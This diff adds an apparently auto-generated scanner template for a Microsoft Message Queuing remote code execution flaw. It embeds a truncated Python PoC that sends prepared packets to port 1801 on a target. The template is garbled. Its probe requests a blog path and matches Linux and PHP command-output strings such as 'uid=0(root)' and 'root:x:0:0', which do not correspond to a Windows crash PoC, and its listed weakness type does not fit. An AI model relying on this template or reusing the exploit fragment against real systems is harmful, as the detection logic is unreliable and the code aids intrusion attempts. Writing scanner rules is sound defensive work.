@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5670'
+Name: 'CVE-2023-21554-Microsoft 消息队列远程代码执行漏洞'
+CVEId: 'CVE-2023-21554'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/posts/cve_2023_21554/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-21554-Microsoft 消息队列远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE — 2023 — 21554—PoC%3C/h1%3E
+  %3Cp%3ECVE-2023-21554 Windows MessageQueuing PoC，分析见 %3Ca href="https://www.zoemurmure.top/posts/cve_2023_21554/"%3Ehttps://www.zoemurmure.top/posts/cve_2023_21554/%3C/a%3E%3C/p%3E
+  %3Cp%3Epoc 文件执行前需要自行修改目标机器 IP 地址%3C/p%3E
+  %3Cp%3Epoc 成功的标志是 mqsvc.exe 进程的崩溃，并没有弹窗信息，需要在类似进程监控器的程序里看到%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719421717187888.png" alt="image"%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2023-21554-PoC
+  CVE-2023-21554 Windows MessageQueuing PoC，分析见 https://www.zoemurmure.top/posts/cve_2023_21554/
+  poc 文件执行前需要自行修改目标机器 IP 地址
+  poc 成功的标志是 mqsvc.exe 进程的崩溃，并没有弹窗信息，需要在类似进程监控器的程序里看到
+  ![](https://www.zoemurmure.top/img/2023-05-16-17-00-24.png)
+  # 需要自行修改 ip_address
+  # 代码中的循环是一开始用于测试的，没有实际用途
+  import socket, time
+  base_path = ".\\data\\"
+  ip_address = "192.168.183.101"
+  port = 1801
+  sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+  sock.connect((ip_address, port))
+  f = open(base_path + "establish_connection.bin", "rb")
+  ec = f.read()
+  f.close()
+  f = open(base_path + "connection_parameters.bin", "rb")
+  cp = f.read()
+  f.close()
+  f = open(base_path + "user_message.bin", "rb")
+  um = f.read()
+  data = bytearray(um)
+  f.close()
+  #f = open(base_path
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9893）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109893
+  https://github.com/zoemurmure/CVE-2023-21554-PoC
+  https://www.zoemurmure.top/img/2023-05-16-17-00-24.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-21554-Microsoft 消息队列远程代码执行漏洞
+    Description: |
+      【语料描述】CVE-2023-21554-Microsoft 消息队列远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE — 2023 — 21554—PoC%3C/h1%3E
+      %3Cp%3ECVE-2023-21554 Windows MessageQueuing PoC，分析见 %3Ca href="https://www.zoemurmure.top/posts/cve_2023_21554/"%3Ehttps://www.zoemurmure.top/posts/cve_2023_21554/%3C/a%3E%3C/p%3E
+      %3Cp%3Epoc 文件执行前需要自行修改目标机器 IP 地址%3C/p%3E
+      %3Cp%3Epoc 成功的标志是 mqsvc.exe 进程的崩溃，并没有弹窗信息，需要在类似进程监控器的程序里看到%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719421717187888.png" alt="image"%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2023-21554-PoC
+      CVE-2023-21554 Windows MessageQueuing PoC，分析见 https://www.zoemurmure.top/posts/cve_2023_21554/
+      poc 文件执行前需要自行修改目标机器 IP 地址
+      poc 成功的标志是 mqsvc.exe 进程的崩溃，并没有弹窗信息，需要在类似进程监控器的程序里看到
+      ![](https://www.zoemurmure.top/img/2023-05-16-17-00-24.png)
+      # 需要自行修改 ip_address
+      # 代码中的循环是一开始用于测试的，没有实际用途
+      import socket, time
+      base_path = ".\\data\\"
+      ip_address = "192.168.183.101"
+      port = 1801
+      sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+      sock.connect((ip_address, port))
+      f = open(base_path + "establish_connection.bin", "rb")
+      ec = f.read()
+      f.close()
+      f = open(base_path + "connection_parameters.bin", "rb")
+      cp = f.read()
+      f.close()
+      f = open(base_path + "user_message.bin", "rb")
+      um = f.read()
+      data = bytearray(um)
+      f.close()
+      #f = open(base_path
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9893）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9893)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9893). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
